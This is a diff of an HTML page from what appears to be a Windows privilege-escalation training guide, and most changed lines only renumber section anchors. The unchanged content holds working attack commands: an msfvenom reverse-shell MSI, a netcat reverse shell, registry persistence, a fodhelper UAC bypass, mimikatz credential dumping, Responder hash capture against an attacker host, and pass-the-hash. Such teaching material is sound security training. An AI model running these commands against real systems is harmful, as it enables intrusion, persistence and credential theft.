 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c">// <bdi dir="ltr">malicious-lib.c – if you know the name of the function the program calls</bdi></span>
 #include &lt;windows.h&gt;
 #include &lt;stdlib.h&gt;
@@ -1027,42 +1082,42 @@ BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpReserved) {
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> the <code>VendorUpdater</code> service (SYSTEM, and the user can restart it) → Procmon: it looks for <code>version.dll</code> in <code>C:\Program Files\Vendor\</code> → <code>NAME NOT FOUND</code> → <code>icacls &quot;C:\Program Files\Vendor&quot;</code> → <code>BUILTIN\Users:(W)</code> → a DLL that adds your user to Administrators in <code>DllMain</code> → <code>sc stop VendorUpdater</code> and <code>sc start VendorUpdater</code> → local admin.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s96"><span class="num">10.</span> Registry Abuse <a class="anchor" href="#Windows-Local-PrivEsc-s96" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s97"><span class="num">10.</span> Registry Abuse <a class="anchor" href="#Windows-Local-PrivEsc-s97" aria-label="Link to this section">#</a></h2>
 <blockquote>
 <p class="k k-warn"><strong>Important note:</strong> most keys under <code>HKLM</code> need admin to write to. So these techniques are <strong>privesc</strong> only if the key&#39;s ACL is weak (check with <code>Get-Acl</code> or <code>accesschk -kw</code>); otherwise they are <strong>persistence</strong> after you become admin.</p>
 </blockquote>
-<h3 id="Windows-Local-PrivEsc-s97">10.1 AlwaysInstallElevated <a class="anchor" href="#Windows-Local-PrivEsc-s97" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s98">10.1 AlwaysInstallElevated <a class="anchor" href="#Windows-Local-PrivEsc-s98" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKCU\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> A policy that lets any <strong>MSI</strong> file install with <strong>SYSTEM</strong> privileges even if an ordinary user started it. <strong>Both values must be 1</strong> (HKLM and HKCU), otherwise it will not work.</p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>msfvenom -p windows/x64/shell_reverse_tcp LHOST=&lt;IP&gt; LPORT=&lt;PORT&gt; -f msi -o evil.msi</code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>msiexec /quiet /qn /i C:\Users\Public\evil.msi</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> You create an MSI containing a payload and install it. <code>/quiet /qn</code> means no interface at all. An alternative without msfvenom: <code>Write-UserAddMSI</code> from PowerUp (it creates an MSI that adds an admin user).</p>
-<h3 id="Windows-Local-PrivEsc-s98">10.2 Service ImagePath <a class="anchor" href="#Windows-Local-PrivEsc-s98" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s99">10.2 Service ImagePath <a class="anchor" href="#Windows-Local-PrivEsc-s99" aria-label="Link to this section">#</a></h3>
 <p class="k k-note">Explained in <strong>7.4 Weak Service Registry Permissions</strong>.</p>
-<h3 id="Windows-Local-PrivEsc-s99">10.3 AppInit_DLLs <a class="anchor" href="#Windows-Local-PrivEsc-s99" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s100">10.3 AppInit_DLLs <a class="anchor" href="#Windows-Local-PrivEsc-s100" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows&quot; -Name LoadAppInit_DLLs,AppInit_DLLs,RequireSignedAppInit_DLLs
 Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows&quot; -Name &quot;LoadAppInit_DLLs&quot; -Value 1
 Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows&quot; -Name &quot;AppInit_DLLs&quot; -Value &quot;C:\Path\To\Library1.dll;C:\Path\To\Library2.dll&quot;</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> The DLLs in <code>AppInit_DLLs</code> are loaded into <strong>every process that loads <code>user32.dll</code></strong> (almost every program with an interface). <code>LoadAppInit_DLLs=1</code> turns the feature on. ⚠️ Since Windows 8 the feature <strong>is disabled automatically if Secure Boot is on</strong>, and <code>RequireSignedAppInit_DLLs=1</code> requires signed DLLs.</p>
-<h3 id="Windows-Local-PrivEsc-s100">10.4 Run / RunOnce <a class="anchor" href="#Windows-Local-PrivEsc-s100" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s101">10.4 Run / RunOnce <a class="anchor" href="#Windows-Local-PrivEsc-s101" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run&quot;
 Get-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce&quot;
 Get-ItemProperty -Path &quot;HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run&quot;
 Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run&quot; -Name &quot;Updater&quot; -Value &quot;C:\Users\Public\evil.exe&quot;</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> The programs here run as soon as any user logs in, <strong>with that user&#39;s privileges</strong>. 🎯 The privesc: if <strong>the exe</strong> listed in <code>HKLM\...\Run</code> is writable (<code>icacls</code>), replace it and wait for an admin to log in → your code runs with their privileges.</p>
-<h3 id="Windows-Local-PrivEsc-s101">10.4.1 Startup Folder <a class="anchor" href="#Windows-Local-PrivEsc-s101" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s102">10.4.1 Startup Folder <a class="anchor" href="#Windows-Local-PrivEsc-s102" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>icacls &quot;C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp&quot;         <span class="c"> # <bdi dir="ltr">All users</bdi></span>
 dir &quot;C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp&quot;
 dir &quot;$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup&quot;              <span class="c"> # <bdi dir="ltr">Current user</bdi></span>
 copy C:\Users\Public\evil.exe &quot;C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\&quot;</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> Any file (exe / bat / lnk) in the <strong>StartUp</strong> folder runs when the user logs in. The <code>ProgramData\...\StartUp</code> folder applies to <strong>all users</strong>: if it is writable (<code>BUILTIN\Users:(W)</code> or <code>(F)</code>), put a payload there and wait for an admin to log in.</p>
-<h3 id="Windows-Local-PrivEsc-s102">10.4.2 Autoruns (every automatic start location) <a class="anchor" href="#Windows-Local-PrivEsc-s102" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s103">10.4.2 Autoruns (every automatic start location) <a class="anchor" href="#Windows-Local-PrivEsc-s103" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://learn.microsoft.com/en-us/sysinternals/downloads/autoruns">Microsoft Sysinternals Autoruns</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\autorunsc64.exe -accepteula -a * -c -h -s &gt; autoruns.csv
 Get-CimInstance Win32_StartupCommand | select Name,Command,Location,User</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> <strong>Autoruns</strong> gathers everything that starts automatically (Run keys, Startup, services, tasks, drivers, Winlogon, AppInit, COM ...) in one place. Check every <code>Command</code> to see whether its file is writable.</p>
-<h3 id="Windows-Local-PrivEsc-s103">10.4.3 COM Hijacking / COM DLL Overwriting <a class="anchor" href="#Windows-Local-PrivEsc-s103" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s104">10.4.3 COM Hijacking / COM DLL Overwriting <a class="anchor" href="#Windows-Local-PrivEsc-s104" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">are COM objects loaded from a writable DLL?</bdi></span>
 Get-ChildItem &quot;HKLM:\SOFTWARE\Classes\CLSID&quot; -ErrorAction SilentlyContinue | %{ (Get-ItemProperty &quot;$($_.PSPath)\InprocServer32&quot; -ErrorAction SilentlyContinue).'(default)' } | ?{ $_ -and $_ -notmatch 'System32|SysWOW64' } | sort -Unique</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> COM objects are identified by a CLSID, and their DLL is set in <code>InprocServer32</code>. Two ways:</p>
@@ -1070,12 +1125,12 @@ Get-ChildItem &quot;HKLM:\SOFTWARE\Classes\CLSID&quot; -ErrorAction SilentlyCont
 <li><strong>COM DLL Overwriting:</strong> if the DLL itself is writable and a privileged process uses it → replace it.</li>
 <li><strong>COM Hijacking:</strong> Windows looks in <code>HKCU\Software\Classes\CLSID</code> <strong>before</strong> <code>HKLM</code>. If a privileged process (running in your user&#39;s session) loads a specific CLSID, you create a copy in HKCU that points to your DLL. (Usually persistence or a UAC bypass more than privesc.) Use <strong>Procmon</strong> with the filters <code>Result = NAME NOT FOUND</code> and <code>Path contains InprocServer32</code> to find CLSIDs that are looked up in HKCU and do not exist.</li>
 </ul>
-<h3 id="Windows-Local-PrivEsc-s104">10.5 Winlogon (Shell / Userinit) <a class="anchor" href="#Windows-Local-PrivEsc-s104" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s105">10.5 Winlogon (Shell / Userinit) <a class="anchor" href="#Windows-Local-PrivEsc-s105" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&quot; | select Shell,Userinit
 Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&quot; -Name &quot;Shell&quot; -Value &quot;explorer.exe, C:\Users\Public\evil.exe&quot;
 Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&quot; -Name &quot;Shell&quot; -Value &quot;explorer.exe&quot;    <span class="c"> # <bdi dir="ltr">restore it</bdi></span></code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> <code>Shell</code> is the program that runs as the interface after login (the default is <code>explorer.exe</code>), and <code>Userinit</code> runs before it. If you put your program after <code>explorer.exe</code> separated by a comma, both run at every login. If you change it to <code>cmd.exe</code> only, the user gets cmd instead of the desktop (very obvious).</p>
-<h3 id="Windows-Local-PrivEsc-s105">10.6 Registry hives (for reference) <a class="anchor" href="#Windows-Local-PrivEsc-s105" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s106">10.6 Registry hives (for reference) <a class="anchor" href="#Windows-Local-PrivEsc-s106" aria-label="Link to this section">#</a></h3>
 <div class="table" tabindex="0"><table><thead><tr>
 <th>Key</th>
 <th>File on disk</th>
@@ -1121,7 +1176,7 @@ Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> <code>reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated</code> = 1 and <strong>the same value in HKCU</strong> → an MSI that adds your user to Administrators → <code>msiexec /quiet /qn /i C:\Temp\add.msi</code> → it installed as SYSTEM → local admin. If only one key = 1, the attack <strong>will not work</strong>.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s106"><span class="num">11.</span> Scheduled Tasks <a class="anchor" href="#Windows-Local-PrivEsc-s106" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s107"><span class="num">11.</span> Scheduled Tasks <a class="anchor" href="#Windows-Local-PrivEsc-s107" aria-label="Link to this section">#</a></h2>
 <figure><img src="../images/diag-lpe-schtask.png" alt="Scheduled task abuse" width="1500" height="606" loading="lazy" decoding="async"><figcaption>The task runs as <strong>SYSTEM</strong>, but the file it runs is <strong>writable</strong>: (1) <code>schtasks /query /v</code> → (2) <code>icacls</code> → <code>Users:(M)</code> → (3) add your command → (4-5) at the first trigger → your command ran as SYSTEM.</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-ScheduledTask | ?{ $_.TaskPath -notlike &quot;\Microsoft*&quot; } | select TaskName,TaskPath,State
 schtasks /query /fo LIST /v
@@ -1144,8 +1199,8 @@ Add-Content &quot;C:\Scripts\backup.ps1&quot; &quot;`nnet localgroup administrat
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> a task called <code>DailyCleanup</code> running as SYSTEM executes <code>C:\Scripts\cleanup.ps1</code> every hour → <code>icacls C:\Scripts\cleanup.ps1</code> → <code>BUILTIN\Users:(M)</code> → <code>Add-Content C:\Scripts\cleanup.ps1 &#39;net localgroup administrators corp\student1 /add&#39;</code> → an hour later you are admin → <strong>put the script back as it was</strong>.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s107"><span class="num">12.</span> UAC Bypass <a class="anchor" href="#Windows-Local-PrivEsc-s107" aria-label="Link to this section">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s108">The idea <a class="anchor" href="#Windows-Local-PrivEsc-s108" aria-label="Link to this section">#</a></h3>
+<h2 id="Windows-Local-PrivEsc-s108"><span class="num">12.</span> UAC Bypass <a class="anchor" href="#Windows-Local-PrivEsc-s108" aria-label="Link to this section">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s109">The idea <a class="anchor" href="#Windows-Local-PrivEsc-s109" aria-label="Link to this section">#</a></h3>
 <p><strong>UAC</strong> makes even an admin run with a <strong>Medium Integrity</strong> token (ordinary rights), and shows a prompt when higher rights are needed. A UAC bypass means you are <strong>already an admin</strong> but want to reach <strong>High Integrity</strong> without the prompt appearing. (Microsoft does not consider UAC a security boundary.)</p>
 <figure><img src="../images/diag-lpe-uac.png" alt="UAC bypass with fodhelper" width="1500" height="551" loading="lazy" decoding="async"><figcaption>(1) your command in <code>HKCU\Software\Classes\ms-settings\Shell\Open\command</code> → (2) <code>fodhelper.exe</code> auto-elevates without a prompt → (3) it reads the handler from HKCU first → (4) your command ran at <strong>High integrity</strong>. For admins only, and it does not work with &quot;Always notify&quot;.</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>whoami /groups | findstr /i &quot;Label&quot;          <span class="c"> # <bdi dir="ltr">Medium Mandatory Level = you need a bypass</bdi></span>
@@ -1181,11 +1236,11 @@ reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System /v Cons
 <td>Asks for consent only for non-Windows programs <strong>(the default)</strong></td>
 </tr>
 </tbody></table></div>
-<h3 id="Windows-Local-PrivEsc-s109">Level 0 – no prompt <a class="anchor" href="#Windows-Local-PrivEsc-s109" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s110">Level 0 – no prompt <a class="anchor" href="#Windows-Local-PrivEsc-s110" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Start-Process -FilePath &quot;powershell.exe&quot; -Verb RunAs
 Start-Process -FilePath &quot;C:\Users\Public\nc64.exe&quot; -ArgumentList &quot;&lt;IP&gt; &lt;PORT&gt; -e cmd.exe&quot; -Verb RunAs -WindowStyle Hidden</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> <code>-Verb RunAs</code> = &quot;Run as administrator&quot;, and since there is no prompt, it elevates immediately.</p>
-<h3 id="Windows-Local-PrivEsc-s110">Level 5 (the default) – fodhelper <a class="anchor" href="#Windows-Local-PrivEsc-s110" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s111">Level 5 (the default) – fodhelper <a class="anchor" href="#Windows-Local-PrivEsc-s111" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/hfiref0x/UACME"><svg aria-hidden="true"><use href="#i-git"/></svg>hfiref0x/UACME</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>New-Item -Path 'HKCU:\Software\Classes\ms-settings\shell\open\command' -Force
 Set-ItemProperty -Path 'HKCU:\Software\Classes\ms-settings\shell\open\command' -Name 'DelegateExecute' -Value '' -Type String
@@ -1195,13 +1250,13 @@ Start-Process &quot;C:\Windows\System32\fodhelper.exe&quot; -WindowStyle Hidden
 <span class="c"># <bdi dir="ltr">cleanup</bdi></span>
 Remove-Item -Path 'HKCU:\Software\Classes\ms-settings' -Recurse -Force</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> <code>fodhelper.exe</code> is a signed Windows program with <strong>auto-elevate</strong> (at level 5 it rises to High without a prompt). When it runs, it opens <code>ms-settings:</code>, and Windows looks for that protocol&#39;s handler in <strong>HKCU first</strong> (which you can write to without admin) before HKCR. So you put your command there and run fodhelper, and your command runs at <strong>High Integrity</strong>. ⚠️ Defender now detects this key. The <strong>UACME</strong> project has dozens of other techniques. It does not work at levels 1 and 2.</p>
-<h3 id="Windows-Local-PrivEsc-s111">Levels 1-4 <a class="anchor" href="#Windows-Local-PrivEsc-s111" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s112">Levels 1-4 <a class="anchor" href="#Windows-Local-PrivEsc-s112" aria-label="Link to this section">#</a></h3>
 <p class="k k-note"><strong>Explanation:</strong> The auto-elevate bypasses do not work. You need another route, such as <strong>AlwaysInstallElevated</strong> (10.1) if enabled, or exploiting a service / task that runs as SYSTEM.</p>
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> a shell as <code>corp\helpdesk</code> (a member of local Administrators), but <code>whoami /groups</code> says <strong>Medium Mandatory Level</strong> → <code>reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /ve /d &quot;cmd.exe /c &lt;command&gt;&quot; /f</code> and <code>reg add ... /v DelegateExecute /f</code> → <code>fodhelper.exe</code> → the command ran at <strong>High</strong> → <code>reg delete HKCU\Software\Classes\ms-settings /f</code>.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s112"><span class="num">13.</span> Windows Hashes <a class="anchor" href="#Windows-Local-PrivEsc-s112" aria-label="Link to this section">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s113">Hash types <a class="anchor" href="#Windows-Local-PrivEsc-s113" aria-label="Link to this section">#</a></h3>
+<h2 id="Windows-Local-PrivEsc-s113"><span class="num">13.</span> Windows Hashes <a class="anchor" href="#Windows-Local-PrivEsc-s113" aria-label="Link to this section">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s114">Hash types <a class="anchor" href="#Windows-Local-PrivEsc-s114" aria-label="Link to this section">#</a></h3>
 <div class="table" tabindex="0"><table><thead><tr>
 <th>Type</th>
 <th>Where</th>
@@ -1237,7 +1292,7 @@ Remove-Item -Path 'HKCU:\Software\Classes\ms-settings' -Recurse -Force</code></p
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>reg query HKLM\System\CurrentControlSet\Control\Lsa /v NoLMHash                 <span class="c"> # <bdi dir="ltr">1 = LM hashes are not stored</bdi></span>
 reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v LMCompatibilityLevel     <span class="c"> # <bdi dir="ltr">missing / 3+ = NTLMv2 only</bdi></span></code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> <code>NoLMHash=1</code> (the default since Vista) means LM is not stored. <code>LMCompatibilityLevel</code>: if it is below 3, the machine may send <strong>Net-NTLMv1</strong> (much easier to crack).</p>
-<h3 id="Windows-Local-PrivEsc-s114">How they are calculated <a class="anchor" href="#Windows-Local-PrivEsc-s114" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s115">How they are calculated <a class="anchor" href="#Windows-Local-PrivEsc-s115" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>LM:
  1. convert the password to uppercase
  2. pad it to 14 characters with NULLs
@@ -1262,20 +1317,20 @@ Net-NTLMv2:
  NTv2 = HMAC-MD5(v2-Hash, SC, CC*)
  response = LMv2 | CC | NTv2 | CC*</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> <strong>LM</strong> is very weak: uppercase only, and split into two 7-character halves that can be cracked separately. <strong>NTLM</strong> is just MD4 without a salt → the same password = the same hash on any machine. <strong>Net-NTLM</strong> is not a stored hash; it is a response to a challenge sent over the network. You cannot Pass-the-Hash with it, but you may be able to crack or relay it.</p>
-<h3 id="Windows-Local-PrivEsc-s115">Dumping hashes <a class="anchor" href="#Windows-Local-PrivEsc-s115" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s116">Dumping hashes <a class="anchor" href="#Windows-Local-PrivEsc-s116" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>mimikatz # privilege::debug
 mimikatz # token::elevate
 mimikatz # lsadump::sam                   # local users' hashes from SAM
 mimikatz # sekurlsa::logonpasswords       # credentials of logged-in users (from LSASS memory)
 mimikatz # lsadump::secrets               # LSA secrets (service passwords, the machine account ...)</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> <code>lsadump::sam</code> reads <strong>SAM</strong> (local users). <code>sekurlsa::logonpasswords</code> reads <strong>LSASS</strong> memory (users logged in now, including domain users). <code>token::elevate</code> lets you impersonate SYSTEM so you can read SAM.</p>
-<h3 id="Windows-Local-PrivEsc-s116">Stealing Net-NTLM with Responder <a class="anchor" href="#Windows-Local-PrivEsc-s116" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s117">Stealing Net-NTLM with Responder <a class="anchor" href="#Windows-Local-PrivEsc-s117" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/lgandx/Responder"><svg aria-hidden="true"><use href="#i-git"/></svg>lgandx/Responder</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>sudo python3 Responder.py -I &lt;INTERFACE&gt;</code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">on the victim – any access to a share on your machine</bdi></span>
 dir \\&lt;ATTACKER_IP&gt;\test</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> Responder runs a fake SMB server. Any machine that tries to reach a share on yours automatically sends the user&#39;s Net-NTLMv2, and Responder displays it. It also poisons LLMNR / NBT-NS (when someone mistypes a machine name on the network).</p>
-<h3 id="Windows-Local-PrivEsc-s117">Cracking <a class="anchor" href="#Windows-Local-PrivEsc-s117" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s118">Cracking <a class="anchor" href="#Windows-Local-PrivEsc-s118" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>curl -L https://raw.githubusercontent.com/danielmiessler/SecLists/master/Passwords/Leaked-Databases/rockyou.txt.tar.gz -o rockyou.txt.tar.gz
 tar -xvf rockyou.txt.tar.gz
 
@@ -1292,9 +1347,9 @@ john --format=netntlmv2 --wordlist=rockyou.txt hash.txt</code></pre></div>
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> admin on <code>WS01</code> → <code>reg save HKLM\SAM sam</code> and <code>reg save HKLM\SYSTEM system</code> → <code>secretsdump.py -sam sam -system system LOCAL</code> → the NT hash of <strong>Administrator (RID 500)</strong> → <code>nxc smb 10.0.10.0/24 -u Administrator -H &lt;hash&gt; --local-auth</code> → the same password on 12 machines (<code>Pwn3d!</code>) → exactly what <strong>LAPS</strong> prevents.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s118"><span class="num">14.</span> Leaked Handles <a class="anchor" href="#Windows-Local-PrivEsc-s118" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s119"><span class="num">14.</span> Leaked Handles <a class="anchor" href="#Windows-Local-PrivEsc-s119" aria-label="Link to this section">#</a></h2>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/lab52io/LeakedHandlesFinder"><svg aria-hidden="true"><use href="#i-git"/></svg>lab52io/LeakedHandlesFinder</a></p>
-<h3 id="Windows-Local-PrivEsc-s119">The idea <a class="anchor" href="#Windows-Local-PrivEsc-s119" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s120">The idea <a class="anchor" href="#Windows-Local-PrivEsc-s120" aria-label="Link to this section">#</a></h3>
 <ul>
 <li><strong>Handle</strong> = a per-process reference to a kernel object (process, thread, token, file). Every process has its own <strong>handle table</strong>, and handles are the main gateway from user mode to privileged objects in the kernel.</li>
 <li><strong>Handle Inheritance:</strong> when a process creates a child process with <code>bInheritHandles = TRUE</code>, every handle marked inheritable <strong>is copied</strong> into the child&#39;s table, <strong>without another permission check</strong>.</li>
@@ -1305,15 +1360,15 @@ john --format=netntlmv2 --wordlist=rockyou.txt hash.txt</code></pre></div>
     L -- &quot;uses the inherited handle&quot; --&gt; X[&quot;Inject / Duplicate Token&lt;br/&gt;→ SYSTEM shell&quot;]</pre></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\LeakedHandlesFinder.exe</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> It enumerates every leaked handle on the system (a low-priv process holding a handle to a high-priv process / thread / token) and can exploit them automatically to start a process with high privileges. The common scenario: third-party programs (updaters, services) start a UI or helper as an ordinary user, and it inherits their handles.</p>
-<h2 id="Windows-Local-PrivEsc-s120"><span class="num">15.</span> Missing Patches &amp; Kernel Exploits <a class="anchor" href="#Windows-Local-PrivEsc-s120" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s121"><span class="num">15.</span> Missing Patches &amp; Kernel Exploits <a class="anchor" href="#Windows-Local-PrivEsc-s121" aria-label="Link to this section">#</a></h2>
 <figure><img src="../images/diag-lpe-kernel.png" alt="From build number to exploit" width="1500" height="374" loading="lazy" decoding="async"><figcaption><code>systeminfo</code> / <code>Get-HotFix</code> → WES-NG / Watson → filter on &quot;Elevation of Privilege&quot; → <strong>try it in a lab with the same build first</strong> → a kernel exploit can crash the machine, so it is the last resort.</figcaption></figure>
-<h3 id="Windows-Local-PrivEsc-s121">WES-NG <a class="anchor" href="#Windows-Local-PrivEsc-s121" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s122">WES-NG <a class="anchor" href="#Windows-Local-PrivEsc-s122" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/bitsadmin/wesng"><svg aria-hidden="true"><use href="#i-git"/></svg>bitsadmin/wesng</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>systeminfo &gt; sysinfo.txt       <span class="c"> # <bdi dir="ltr">on the victim</bdi></span></code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>python3 wes.py --update
 python3 wes.py sysinfo.txt -i &quot;Elevation of Privilege&quot; --exploits-only</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> It takes the output of <code>systeminfo</code>, compares it with Microsoft&#39;s database, and lists the CVEs the machine is not patched for. <code>-i &quot;Elevation of Privilege&quot;</code> filters for privesc only, and <code>--exploits-only</code> for those with a public exploit. ⚠️ Kernel exploits can crash the machine: last resort.</p>
-<h3 id="Windows-Local-PrivEsc-s122">HiveNightmare / SeriousSAM (CVE-2021-36934) <a class="anchor" href="#Windows-Local-PrivEsc-s122" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s123">HiveNightmare / SeriousSAM (CVE-2021-36934) <a class="anchor" href="#Windows-Local-PrivEsc-s123" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/GossiTheDog/HiveNightmare"><svg aria-hidden="true"><use href="#i-git"/></svg>GossiTheDog/HiveNightmare</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>icacls C:\Windows\System32\config\SAM
 <span class="c"># <bdi dir="ltr">if you see:  BUILTIN\Users:(I)(RX)  → the machine is vulnerable</bdi></span>
@@ -1323,7 +1378,7 @@ vssadmin list shadows           <span class="c"> # <bdi dir="ltr">there must be 
 <blockquote>
